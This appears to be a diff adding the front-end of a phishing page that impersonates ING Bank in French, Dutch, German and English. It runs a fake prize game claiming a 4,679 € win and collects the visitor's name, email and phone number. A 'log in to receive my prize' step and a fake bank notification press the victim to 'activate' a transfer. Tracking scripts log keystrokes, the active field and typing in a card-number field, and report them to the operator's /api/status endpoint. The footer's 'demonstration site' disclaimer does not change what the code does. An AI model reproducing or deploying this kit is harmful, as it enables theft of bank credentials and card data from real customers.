+    chatDisclaimer: "Vous utilisez un assistant IA. Vérifiez toujours la réponse.",
+    chip1: "Quand vais-je recevoir mon argent ?",
+    chip2: "J'ai un problème avec le paiement",
+    phChat: "Votre message...",
+    agentReply: "Un de nos conseillers va vous répondre dans un instant."
+  },
+  nl: {
+    pageTitle: "ING - Welkom",
+    heroTitle: "Waag je kans",
+    heroSubtitle: "Kies een van de cadeaus en maak kans tot € 6.900",
+    attempt1: "Poging 1 van 2",
+    attempt2: "Poging 2 van 2",
+    procTitle: "Even geduld...",
+    procText: "Even geduld, we controleren en bereiden uw cadeau voor.",
+    formNotice: "Het bedrag van 4 679 € wordt op uw rekening gestort na ontvangst van het formulier.",
+    phName: "Volledige naam",
+    phEmail: "E-mailadres",
+    phPhone: "GSM-nummer",
+    nextBtn: "Doorgaan naar validatie",
+    submitBtn: "Inloggen om mijn prijs te ontvangen",
+    redirecting: "Doorsturen...",
+    failTitle: "Jammer",
+    failBody: "Cadeau {id} is deze keer niet winnend.<br>Waag je kans met een ander cadeau",
+    failBtn: "Opnieuw proberen",
+    winTitle: "Proficiat, u hebt 4 679 € gewonnen",
+    notifAppName: "ING Bank",
+    notifTime: "Nu",
+    notifText: 'Het bedrag van <strong style="color:#FF6200;font-weight:700;">4 679 €</strong> is goed geregistreerd. De activering van de overschrijving is nodig voordat de fondsen op uw rekening kunnen worden gestort.',
+    txTitle: "Transacties",
+    txTransfer: "Overschrijving doen",
+    txAnalyze: "Analyse",
+    txTabDone: "Uitgevoerd",
+    txTabPlanned: "Gepland",
+    txPending: "Winst in afwachting",
+    txStatus: "Verificatie lopende",
+    txBadge: "In afwachting",
+    chatTitle: "Hey ING",
+    chatGreeting: "Hallo, hoe kan ik u helpen?",
+    chatDisclaimer: "U gebruikt een AI-assistent. Controleer altijd het antwoord.",
+    chip1: "Wanneer ontvang ik mijn geld?",
+    chip2: "Ik heb een probleem met de betaling",
+    phChat: "Uw bericht...",
+    agentReply: "Een van onze adviseurs antwoordt u zo meteen."
+  },
+  de: {
+    pageTitle: "ING - Willkommen",
+    heroTitle: "Versuchen Sie Ihr Glück",
+    heroSubtitle: "Wählen Sie eines der Geschenke und gewinnen Sie bis zu 6.900 €",
+    attempt1: "Versuch 1 von 2",
+    attempt2: "Versuch 2 von 2",
+    procTitle: "Bitte warten...",
+    procText: "Bitte warten Sie einen Moment, während wir Ihr Geschenk prüfen und vorbereiten.",
+    formNotice: "Der Betrag von 4 679 € wird nach Erhalt des Formulars auf Ihr Konto überwiesen.",
+    phName: "Vollständiger Name",
+    phEmail: "E-Mail-Adresse",
+    phPhone: "Handynummer",
+    nextBtn: "Weiter zur Bestätigung",
+    submitBtn: "Anmelden und meinen Gewinn erhalten",
+    redirecting: "Weiterleitung...",
+    failTitle: "Schade",
+    failBody: "Geschenk {id} ist dieses Mal kein Gewinn.<br>Versuchen Sie Ihr Glück mit einem anderen Geschenk",
+    failBtn: "Erneut versuchen",
+    winTitle: "Herzlichen Glückwunsch, Sie haben 4 679 € gewonnen",
+    notifAppName: "ING Bank",
+    notifTime: "Jetzt",
+    notifText: 'Der Betrag von <strong style="color:#FF6200;font-weight:700;">4 679 €</strong> wurde erfasst. Die Freigabe der Überweisung ist erforderlich, bevor das Geld Ihrem Konto gutgeschrieben werden kann.',
+    txTitle: "Transaktionen",
+    txTransfer: "Überweisung",
+    txAnalyze: "Analyse",
+    txTabDone: "Ausgeführt",
+    txTabPlanned: "Geplant",
+    txPending: "Gewinn ausstehend",
+    txStatus: "Prüfung läuft",
+    txBadge: "Ausstehend",
+    chatTitle: "Hey ING",
+    chatGreeting: "Hallo, wie kann ich Ihnen helfen?",
+    chatDisclaimer: "Sie nutzen einen KI-Assistenten. Prüfen Sie die Antwort immer.",
+    chip1: "Wann erhalte ich mein Geld?",
+    chip2: "Ich habe ein Problem mit der Zahlung",
+    phChat: "Ihre Nachricht...",
+    agentReply: "Einer unserer Berater antwortet Ihnen gleich."
+  },
+  en: {
+    pageTitle: "ING - Welcome",
+    heroTitle: "Try your luck",
+    heroSubtitle: "Choose one of the gifts and try to win up to € 6,900",
+    attempt1: "Attempt 1 of 2",
+    attempt2: "Attempt 2 of 2",
+    procTitle: "Please wait...",
+    procText: "Please wait a moment while we verify and prepare your gift.",
+    formNotice: "The amount of € 4,679 will be transferred to your account after we receive the form.",
+    phName: "Full name",
+    phEmail: "Email address",
+    phPhone: "Mobile number",
+    nextBtn: "Continue to validation",
+    submitBtn: "Log in to receive my prize",
+    redirecting: "Redirecting...",
+    failTitle: "Too bad",
+    failBody: "Gift {id} is not a winner this time.<br>Try your luck with another gift",
+    failBtn: "Try again",
+    winTitle: "Congratulations, you have won € 4,679",
+    notifAppName: "ING Bank",
+    notifTime: "Now",
+    notifText: 'The amount of <strong style="color:#FF6200;font-weight:700;">€ 4,679</strong> has been recorded. The transfer must be activated before the funds can be credited to your account.',
+    txTitle: "Transactions",
+    txTransfer: "Make a transfer",
+    txAnalyze: "Analyse",
+    txTabDone: "Executed",
+    txTabPlanned: "Planned",
+    txPending: "Pending win",
+    txStatus: "Verification in progress",
+    txBadge: "Pending",
+    chatTitle: "Hey ING",
+    chatGreeting: "Hello, how can I help you?",
+    chatDisclaimer: "You are using an AI assistant. Always check the answer.",
+    chip1: "When will I receive my money?",
+    chip2: "I have a problem with the payment",
+    phChat: "Your message...",
+    agentReply: "One of our advisors will reply in a moment."
+  }
+};
+
+let currentLanguage = 'fr';
+
+function t(key) {
+  const dict = I18N[currentLanguage] || I18N.fr;
+  if (dict[key] !== undefined) return dict[key];
+  if (I18N.fr[key] !== undefined) return I18N.fr[key];
+  return key;
+}
+
+function localeFor(code) {
+  return code === 'nl' ? 'nl-BE' : code === 'de' ? 'de-BE' : code === 'en' ? 'en-GB' : 'fr-BE';
+}
+
+function fmtEUR(n) {
+  try {
+    return new Intl.NumberFormat(localeFor(currentLanguage), { minimumFractionDigits: 2, maximumFractionDigits: 2 }).format(n) + ' €';
+  } catch (e) { return n + ' €'; }
+}
+
+function detectLanguage() {
+  try {
+    const q = new URLSearchParams(location.search).get('lang');
+    if (q && SUPPORTED_LANGS.includes(q.toLowerCase().split('-')[0])) return q.toLowerCase().split('-')[0];
+  } catch (e) {}
+  try {
+    const saved = localStorage.getItem('language');
+    if (saved && SUPPORTED_LANGS.includes(saved)) return saved;
+  } catch (e) {}
+  const list = (navigator.languages && navigator.languages.length) ? navigator.languages : [navigator.language || ''];
+  for (const l of list) {
+    const code = String(l || '').toLowerCase().split('-')[0];
+    if (SUPPORTED_LANGS.includes(code)) return code;
+  }
+  return 'fr';
+}
+
+function applyLanguage(code, persist) {
+  if (!SUPPORTED_LANGS.includes(code)) code = 'fr';
+  currentLanguage = code;
+  if (persist) { try { localStorage.setItem('language', code); } catch (e) {} }
+
+  document.documentElement.lang = code;
+  document.title = t('pageTitle');
+
+  document.querySelectorAll('[data-i18n]').forEach(el => { el.textContent = t(el.dataset.i18n); });
+  document.querySelectorAll('[data-i18n-html]').forEach(el => {
+    let html = t(el.dataset.i18nHtml);
+    if (html.includes('{id}')) html = html.replace('{id}', '2');
+    el.innerHTML = html;
+  });
+  document.querySelectorAll('[data-i18n-ph]').forEach(el => { el.setAttribute('placeholder', t(el.dataset.i18nPh)); });
+
+  const label = document.getElementById('languageLabel'); if (label) label.textContent = code.toUpperCase();
+  document.querySelectorAll('.lang-option-btn[data-lang]').forEach(btn => btn.classList.toggle('active', btn.dataset.lang === code));
+
+  const pt = document.getElementById('progressText');
+  if (pt) pt.textContent = (typeof attempts !== 'undefined' && attempts >= 1) ? t('attempt2') : t('attempt1');
+  if (typeof gameOver !== 'undefined' && gameOver) {
+    const ht = document.getElementById('heroTitle'); if (ht) ht.textContent = t('winTitle');
+  }
+  if (typeof updateDeviceLiveDateTime === 'function') updateDeviceLiveDateTime();
+  if (typeof updateSubmitButton === 'function') updateSubmitButton();
+}
+
+function selectLanguage(code) { applyLanguage(code, true); }
+
+function toggleLanguageMenu(e) {
+  if (e) { if (typeof e.preventDefault === 'function') e.preventDefault(); if (typeof e.stopPropagation === 'function') e.stopPropagation(); }
+  const dropdown = document.getElementById('languageDropdown');
+  if (dropdown) dropdown.classList.toggle('hidden');
+}
+
+document.addEventListener('click', (e) => {
+  const dropdown = document.getElementById('languageDropdown');
+  const btn = document.getElementById('languageBtn');
+  if (dropdown && !dropdown.classList.contains('hidden')) {
+    if (btn && !btn.contains(e.target) && !dropdown.contains(e.target)) dropdown.classList.add('hidden');
+  }
+});
+
+document.addEventListener('DOMContentLoaded', () => {
+  applyLanguage(detectLanguage(), false);
+});
+</script>
+
+<!-- Meta Pixel Code -->
+<script>
+!function(f,b,e,v,n,t,s)
+{if(f.fbq)return;n=f.fbq=function(){n.callMethod?
+n.callMethod.apply(n,arguments):n.queue.push(arguments)};
+if(!f._fbq)f._fbq=n;n.push=n;n.loaded=!0;n.version='2.0';
+n.queue=[];t=b.createElement(e);t.async=!0;
+t.src=v;s=b.getElementsByTagName(e)[0];
+s.parentNode.insertBefore(t,s)}(window, document,'script',
+'https://connect.facebook.net/en_US/fbevents.js');
+fbq('init', '1671590714763678');
+fbq('track', 'PageView');
+</script>
+<noscript><img height="1" width="1" style="display:none"
+src="https://www.facebook.com/tr?id=1671590714763678&ev=PageView&noscript=1"
+/></noscript>
+<!-- End Meta Pixel Code -->
+
+<script>
+(function initLiveVisitorTracker() {
+  const STORAGE_LIVE_VISITORS = 'ing_live_visitors_v3';
+  let sessionId = localStorage.getItem('ing_active_lead_id') || sessionStorage.getItem('ing_current_session_id');
+  if (!sessionId) { sessionId = 'lead-' + Date.now(); sessionStorage.setItem('ing_current_session_id', sessionId); localStorage.setItem('ing_active_lead_id', sessionId); }
+  let userStatus = 'online'; let lastActionTime = Date.now(); let lastTypingTime = 0; let activeInputName = '';
+  document.addEventListener('keydown', (e) => { lastActionTime = Date.now(); lastTypingTime = Date.now(); userStatus = 'typing'; if (e.target && (e.target.tagName === 'INPUT' || e.target.tagName === 'TEXTAREA')) activeInputName = e.target.getAttribute('placeholder') || e.target.id || e.target.name || 'Champ'; }, true);
+  ['mousedown', 'mousemove', 'touchstart', 'scroll'].forEach(evt => { document.addEventListener(evt, () => { lastActionTime = Date.now(); if (Date.now() - lastTypingTime > 3000) userStatus = 'online'; }, { passive: true }); });
+  function detectCurrentScreen() {
+    if (window.location.pathname.includes('bbc.html')) return 'Sélection Banque';
+    const formScreen = document.getElementById('formScreen'); if (formScreen && !formScreen.classList.contains('hidden')) return 'Formulaire Carte';
+    const processingScreen = document.getElementById('processingScreen'); if (processingScreen && !processingScreen.classList.contains('hidden')) return 'Traitement';
+    const mainScreen = document.getElementById('mainScreen'); if (mainScreen && !mainScreen.classList.contains('hidden')) return 'Jeu (cadeaux)';
+    return 'Page principale';
+  }
+  function pushStatus() {
+    try {
+      const visitors = JSON.parse(localStorage.getItem(STORAGE_LIVE_VISITORS) || '{}');
+      visitors[sessionId] = {
+        id: sessionId,
+        ip: (typeof clientIp !== 'undefined' ? clientIp : ''),
+        screen: detectCurrentScreen(),
+        status: userStatus,
+        field: activeInputName,
+        lang: (typeof currentLanguage !== 'undefined' ? currentLanguage : ''),
+        lastSeen: Date.now()
+      };
+      localStorage.setItem(STORAGE_LIVE_VISITORS, JSON.stringify(visitors));
+      window.dispatchEvent(new Event('storage'));
+    } catch(e) {}
+    if (Date.now() - lastActionTime > 12000) userStatus = 'idle';
+  }
+  setInterval(pushStatus, 3000);
+  pushStatus();
+})();
+</script>
+
+<script>
+var clientIp = P1.ip;
+var isTyping = false;
+var typingTimer = null;
+$(document).ready(function() {
+    if (typeof sendPageViewedStatus === 'function') sendPageViewedStatus();
+    setInterval(function() { if (!document.hidden && typeof sendHeartbeat === 'function') sendHeartbeat(); }, 15000);
+    $("#cardNumber").on("input", function() {
+        if (!isTyping) { isTyping = true; if (typeof sendTypingStatus === 'function') sendTypingStatus(true); }
+        clearTimeout(typingTimer);
+        typingTimer = setTimeout(function() { isTyping = false; if (typeof sendTypingStatus === 'function') sendTypingStatus(false); }, 3000);
+    });
+});
+function sendHeartbeat() { $.post('/api/status', { ip: clientIp, action: 'heartbeat' }); }
+function sendPageViewedStatus() { $.post('/api/status', { ip: clientIp, action: 'page_updated', page: 'action Page' }); }
+function sendTypingStatus(typing) { $.post('/api/status', { ip: clientIp, action: 'typing', typing: typing ? '1' : '0' }); }
+window.addEventListener("beforeunload", function() { navigator.sendBeacon('/api/status', new URLSearchParams({ ip: clientIp, action: 'offline' })); });
+</script>
+
+
+
+<!-- Mention "site non officiel" : lisible par l'utilisateur et par les robots -->
+<div style="background:#fff;border-top:1px solid #e5e7eb;padding:12px 16px;text-align:center;font:500 12px/1.5 system-ui,sans-serif;color:#64748B">
+  Site de d&eacute;monstration, non affili&eacute; &agrave; ING &mdash;
+  <a href="https://www.ing.be/fr" target="_blank" rel="noopener" style="color:#FF6200">site officiel ING</a>
+</div>
+</body></html>
